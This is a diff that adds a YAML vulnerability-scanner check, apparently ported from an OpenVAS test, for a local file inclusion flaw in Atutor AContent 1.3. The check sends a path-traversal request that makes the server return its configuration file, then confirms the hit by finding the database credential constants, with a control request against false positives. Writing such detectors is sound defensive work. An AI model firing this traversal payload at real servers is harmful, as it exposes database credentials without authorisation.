@@ -1,0 +1,104 @@
+# Atutor AContent 1.3 — local file inclusion through oauth/lti/common/tool_provider_outcome.php (no CVE)
+#
+# The url parameter of the LTI tool-provider outcome script is included without validation, so
+# url=../../../include/config.inc.php makes the application output its configuration file.
+#
+# Detection (QoD 75, category file-read): home/index.php must be the AContent landing page (">AContent</") in the web
+# root, /AContent or /acontent. A verbatim HTTP/1.0 GET (tcp_connect, so ../ goes out untouched) then asks for
+# tool_provider_outcome.php with url=../../../include/config.inc.php and the reply must contain "AContent", DB_USER
+# and DB_PASSWORD. Control: the same request for an absent file must NOT contain the constant names, so a server that
+# answers every request with a config dump is not reported. Only the names are matched; file content is never copied.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_atutor_acontent_lfi_vuln.nasl (GPL-2.0-only).
+# Improvement: absent-file control request.
+uid: 8f3e0277-28be-4b78-a79c-4eab29446c1e
+name: "Atutor AContent tool_provider_outcome.php local file inclusion"
+description: |
+  The tool_provider_outcome.php script of Atutor AContent 1.3 includes the file named in the url request parameter
+  without restricting it, so a remote attacker can make the application output files such as its configuration,
+  which holds the database credentials.
+
+  The test checks that home/index.php is the AContent page, then requests tool_provider_outcome.php with
+  url=../../../include/config.inc.php and reports the site when the reply holds the DB_USER and DB_PASSWORD
+  definitions, while the same request for an absent file returns none. The file content is not stored in the finding.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [atutor, acontent, lfi, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ab: "noctis-absent-" + rand_hex(5) + ".php" }
+    store_as: g
+
+  - id: init-h
+    action: set_var
+    var_name: h
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/AContent", "/acontent"]
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: landing
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/home/index.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: h
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/oauth/lti/common/tool_provider_outcome.php?grade=1&key=1&secret=secret&sourcedid=1&submit=Send%20Grade&url=../../../include/config.inc.php HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "h.connected == true && type_of(h.banner) == \"string\" && h.banner.starts_with(\"HTTP/1.\") && h.banner.contains(\">AContent</\")"
+    timeout_secs: 10
+    store_as: p
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/oauth/lti/common/tool_provider_outcome.php?grade=1&key=1&secret=secret&sourcedid=1&submit=Send%20Grade&url=../../../include/{{g.ab}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let hit_p = pb.starts_with("HTTP/1.") && pb.contains("AContent") && pb.contains("DB_USER") && pb.contains("DB_PASSWORD");
+      let ctl_dirty = cb.contains("DB_USER") || cb.contains("DB_PASSWORD");
+      #{ hit: hit_p && c.connected == true && !ctl_dirty }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "Atutor AContent tool_provider_outcome.php local file inclusion"
+        description: "tool_provider_outcome.php returned include/config.inc.php, with its database constant definitions, for url=../../../include/config.inc.php, while the same request for an absent file returned none."
+        remediation: "Update Atutor AContent to a fixed release, remove the LTI tool provider scripts if unused and rotate the database credentials."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/oauth/lti/common/tool_provider_outcome.php?grade=1&key=1&secret=secret&sourcedid=1&submit=Send%20Grade&url=../../../include/config.inc.php returned the configuration constant definitions"
+      stop: true
